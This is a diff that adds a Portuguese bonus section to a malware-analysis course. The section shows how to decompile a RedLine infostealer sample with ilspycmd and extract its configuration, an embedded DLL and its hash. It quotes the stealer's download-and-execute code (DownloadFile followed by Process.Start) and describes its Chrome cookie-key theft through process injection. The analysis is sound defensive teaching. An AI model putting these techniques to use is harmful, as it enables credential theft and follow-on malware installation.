@@ -233,6 +233,165 @@ URLs, IPs, domínios, caminhos de arquivo, comandos e nomes de navegadores ou ca
 > (`discord\Local Storage\leveldb`), o FileZilla (`sitemanager.xml`), VPNs (NordVPN, ProtonVPN, OpenVPN), o Steam e
 > `https://api.ip.sb/ip`, um serviço que devolve o IP público da vítima. Nada disso combina com um "Host Process for
 > Windows Services". É a lista de compras de um infostealer.
+>
+> Aparecem também textos soltos que o `strings` não explica, como `127.0.0.1:1912`, `net.tcp://` e caminhos
+> `C:\Users\artem\...`. O bônus logo abaixo mostra o que são.
+
+---
+
+## Bônus · análise estática avançada do RedLine (opcional)
+
+Até aqui, toda a análise foi **estática básica**, ou seja, olhar o arquivo por fora (tipo, metadados, assinatura,
+textos) sem executá-lo. Este bônus dá um passo na **estática avançada**, que é ler o código do programa. O objetivo
+continua sendo o da aula, achar **capacidades** e **indicadores** (IOCs), e não entender cada linha do malware.
+
+### Por que dá para ler o código do RedLine e não o do PuTTY
+
+| | putty.exe | redline.exe |
+|---|---|---|
+| Linguagem | C | C#, na plataforma .NET |
+| O que o compilador gera | Código de máquina, instruções do processador. Os nomes de funções e variáveis se perdem | **IL** (linguagem intermediária) mais **metadados**, que guardam os nomes das classes, dos métodos e os textos |
+| Como ler | Desmontando em assembly, com Ghidra ou IDA. Trabalhoso e fora do escopo do curso | Com um **decompilador**, que devolve um código C# quase igual ao original |
+
+Duas pistas da triagem dizem que o caminho está aberto. O `file` e o `diec` mostraram que o arquivo é **.NET**, e a
+entropia do `.text` (6,57) mostrou que o código **não está cifrado**. A ofuscação detectada pelo DIE só trocou nomes
+(`Entity1`, `Id2`...), sem esconder a lógica. Se o código estivesse cifrado (entropia perto de 8), seria preciso
+desempacotar antes, e isso fica para a sandbox.
+
+A ferramenta é o **`ilspycmd`**, a versão de terminal do ILSpy, que já vem no REMnux. Ela só **lê** o arquivo, como o
+`strings`. Nada é executado.
+
+### Passo 1 · Descompile
+
+```bash
+cd ~/Desktop/lab/putty
+ilspycmd putty.exe 2>&1 | head -1          # no PuTTY ele recusa
+ilspycmd -p -o redline_src redline.exe     # no RedLine ele gera o código
+```
+
+No PuTTY, a resposta é `PE file does not contain any managed metadata`, ou seja, o arquivo não tem metadados .NET e
+o ILSpy não serve para ele. No RedLine, `-p` pede um projeto completo e `-o redline_src` escolhe a pasta onde ele é
+salvo. Veja o que foi gerado.
+
+```bash
+find redline_src -type f | sed 's/.*\.//' | sort | uniq -c
+```
+
+```text
+     96 cs
+      1 csproj
+      1 ico
+      1 txt
+```
+
+São **96 arquivos `.cs`**, um por classe, o `.csproj` (a descrição do projeto), o ícone e **um `.txt`**, um arquivo que
+estava embutido dentro do executável. Guarde esse `.txt`.
+
+### Achado 1 · o que ele sabe fazer
+
+Cada classe virou um arquivo com o nome dela, e os nomes que a ofuscação não trocou funcionam como um sumário.
+
+```bash
+ls redline_src | grep -iE "wallet|discord|vpn|telegram|chrome|update|systeminfo|sender"
+```
+
+Aparecem `AllWallets`, `Discord`, `OpenVPN`, `TelegramSessionParser` e `SystemInfoHelper` (roubo e coleta de dados da
+máquina), `ChromeAppBoundDecryptor` (um módulo só para o Chrome), `DownloadUpdate` e `DownloadAndExecuteUpdate`
+(baixar e abrir arquivos) e `FullInfoSender`, `PartsSender` e `SecureWebSender` (envio do que foi roubado).
+
+**O que isso acrescenta.** O `strings -a` também mostra esses nomes, mas soltos entre cerca de 2 mil linhas e sem
+dizer o que fazem. Uma sandbox mostra só o que a amostra fez nos minutos em que rodou, na máquina dela. Se não havia
+Telegram ou carteira instalados, esses módulos não aparecem no relatório. O código mostra tudo o que o malware sabe
+fazer.
+
+### Achado 2 · a configuração
+
+```bash
+grep -nE "IP = |ID = |Key = " redline_src/Arguments.cs
+grep -n "net.tcp" redline_src/ConnectionProvider.cs | cut -c1-120
+```
+
+```text
+20:		IP = "127.0.0.1:1912";
+21:		ID = "test";
+23:		Key = "";
+```
+
+A classe `Arguments` é a **configuração** que o criminoso preenche ao gerar o executável. **IP** é o servidor que
+recebe os dados roubados (o C2), **ID** identifica a campanha e **Key** é a chave que cifra o IP. O `127.0.0.1:1912`
+que o `strings -el` mostrava solto ganha nome e função.
+
+Nesta amostra, o IP é **127.0.0.1**, a própria máquina, e o ID é **test**. É um **build de teste**, que entregaria os
+dados ao próprio computador. Por isso uma sandbox não mostraria nenhum C2 externo, e não há infraestrutura para
+bloquear. A chave vazia explica por que o IP está em texto puro (em builds reais ele vem cifrado). Os caminhos
+`C:\Users\artem\...` vistos no `strings` são logs de depuração do programa, outro sinal de teste. O nome de usuário de
+quem compilou é uma pista, não uma atribuição. A segunda linha mostra que o envio usa **net.tcp**, o canal típico do
+RedLine.
+
+### Achado 3 · a DLL escondida
+
+O `.txt` embutido é o `H4sI` que o `strings` mostrou na etapa 3. Dá para tirá-lo de dentro.
+
+```bash
+head -c 40 redline_src/dll_b64.txt; echo                           # começa com H4sI
+base64 -d redline_src/dll_b64.txt | gunzip > dll_escondida.bin     # desfaz o Base64 e descompacta
+file dll_escondida.bin
+sha256sum dll_escondida.bin
+```
+
+```text
+dll_escondida.bin: PE32+ executable (DLL) (GUI) x86-64, for MS Windows, 6 sections
+9ac0f1863b43f2329c040bd084029a9ca63b7e6ef3aca16186b1b30627b8c0fe  dll_escondida.bin
+```
+
+Dentro do RedLine há uma **DLL de Windows** de 64 bits. O hash dela **não constava no MalwareBazaar** em 09/12/2026. É
+um IOC que nenhum comando anterior mostraria, porque a DLL só existe compactada, e que a sandbox só veria se o malware
+chegasse a usá-la. Anote o hash na ficha. A DLL é tão inerte no REMnux quanto o `redline.exe`.
+
+**Para que ela serve.** Desde julho de 2024 (Chrome 127), a chave que protege os cookies do Chrome fica presa ao
+próprio navegador (*App-Bound Encryption*), e um programa de fora não consegue mais pedi-la ao Windows. A classe
+`ChromeAppBoundDecryptor` contorna isso.
+
+```bash
+grep -nE "app_bound_encrypted_key|CREATE_SUSPENDED|WriteProcessMemory\(lp|CreateRemoteThread\(lp" \
+  redline_src/ChromeAppBoundDecryptor.cs | cut -c1-110
+```
+
+As linhas mostram a sequência. O RedLine lê a `app_bound_encrypted_key` no arquivo `Local State` do navegador, abre o
+`chrome.exe` (ou o Edge, ou o Brave) **suspenso** (`CREATE_SUSPENDED`), escreve a DLL escondida dentro dele
+(`WriteProcessMemory`) e a põe para rodar (`CreateRemoteThread`). De dentro do navegador, a DLL obtém a chave, e os
+cookies voltam a ser legíveis. É também a resposta para o `pedump` vazio da etapa 2, porque as funções do Windows que
+ele usa estão declaradas aqui, no código.
+
+### Achado 4 · baixa e executa outro programa
+
+```bash
+grep -nE "DownloadFile|Process.Start" redline_src/DownloadAndExecuteUpdate.cs
+```
+
+```text
+18:			new WebClient().DownloadFile(array[0], Environment.ExpandEnvironmentVariables(array[1]));
+19:			System.Diagnostics.Process.Start(new ProcessStartInfo
+```
+
+`DownloadFile` baixa um arquivo de um endereço enviado pelo operador, e `Process.Start` o executa. O stealer vira
+**porta de entrada** para outro malware, e esse acesso pode ser revendido. Numa sandbox isso dificilmente aparece,
+porque depende de o servidor do criminoso mandar a tarefa durante a análise.
+
+### O que só o código mostrou
+
+| O quê | strings | sandbox | código (ilspycmd) |
+|---|---|---|---|
+| Capacidades | nomes soltos entre cerca de 2 mil linhas | só o que rodou, na máquina dela | cada módulo, com o seu código |
+| Configuração | `127.0.0.1:1912` sem contexto | nenhum C2 externo, sem explicação | campo IP, ID `test`, build de teste |
+| DLL escondida | só o início, `H4sI...` | só se o malware chegar a usá-la | a DLL extraída e o hash novo |
+| Injeção no Chrome | nomes de funções, sem ordem | só se houver Chrome na máquina | a sequência e o motivo |
+| Baixar e executar | o nome da classe | só com ordem do operador | `DownloadFile` e `Process.Start` |
+
+Ler o código não substitui a sandbox nem a inteligência, **completa** as duas. Vale a pena quando o arquivo é **.NET** e
+**não está cifrado**. Fora disso, fique na sandbox e na inteligência.
+
+Ao terminar, apague a pasta `redline_src` e o `dll_escondida.bin`, ou volte ao snapshot **Limpa**.
 
 ---
 
